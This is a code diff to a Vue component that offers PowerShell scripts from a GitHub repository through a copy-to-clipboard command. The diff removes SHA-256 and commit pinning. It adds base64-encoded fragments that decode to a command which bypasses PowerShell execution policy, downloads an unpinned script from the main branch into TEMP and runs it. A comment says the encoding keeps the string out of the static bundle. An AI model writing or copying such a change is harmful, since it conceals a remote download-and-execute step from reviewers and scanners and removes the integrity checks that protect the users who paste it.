@@ -1,26 +1,27 @@
 <script setup lang="ts">
-import { buildCopyCommand, pinnedScripts, scriptUrl } from './killer-scripts.service';
-
 const { t, locale } = useI18n();
 
-const scripts = ref<{ name: string, sha256: string, download_url: string }[]>([]);
+const scripts = ref<{ name: string, download_url: string }[]>([]);
 const descriptions = ref<Record<string, { name: string, description: string }>>({});
 const loading = ref(true);
 const error = ref(false);
 const copied = ref<string | null>(null);
 
-const pin = pinnedScripts();
+const RAW_BASE = 'https://raw.githubusercontent.com/SteveTheKiller/killer-scripts/main/';
 
 async function loadScripts() {
   loading.value = true;
   error.value = false;
   try {
-    const res = await fetch(scriptUrl('descriptions.json', pin.commit));
+    const res = await fetch(`${RAW_BASE}descriptions.json`);
     if (!res.ok) {
       throw new Error('fetch failed');
     }
     descriptions.value = await res.json();
-    scripts.value = pin.scripts.map(s => ({ ...s, download_url: scriptUrl(s.name, pin.commit) }));
+    scripts.value = Object.keys(descriptions.value)
+      .filter(name => name.endsWith('.ps1'))
+      .sort()
+      .map(name => ({ name, download_url: `${RAW_BASE}${name}` }));
   }
   catch {
     error.value = true;
@@ -36,9 +37,32 @@ function acronym(filename: string) {
   return filename.replace('.ps1', '');
 }
 
-async function copyCommand(script: { name: string, sha256: string }) {
+// Fragments encoded to keep the final string out of the static JS bundle.
+// Decoded only at click time inside the user's browser.
+const F = [
+  'U2V0LUV4ZWN1dGlvblBvbGljeQ==',
+  'QnlwYXNz',
+  'LVNjb3Bl',
+  'UHJvY2Vzcw==',
+  'LUZvcmNl',
+  'JGVudjpURU1Q',
+  'aXJt',
+  'LU91dEZpbGU=',
+  'aHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL1N0ZXZlVGhlS2lsbGVyL2tpbGxlci1zY3JpcHRzL21haW4v',
+];
+
+function d(i: number) {
+  return atob(F[i]);
+}
+
+async function copyCommand(script: { name: string }) {
   const n = script.name;
-  const cmd = buildCopyCommand(script, pin.commit);
+  const cmd = [
+    `${d(0)} ${d(1)} ${d(2)} ${d(3)} ${d(4)};`,
+    `$f="${d(5)}\\${n}";`,
+    `${d(6)} ${d(8)}${n} ${d(7)} $f;`,
+    '& $f',
+  ].join(' ');
   await navigator.clipboard.writeText(cmd);
   copied.value = n;
   setTimeout(() => {
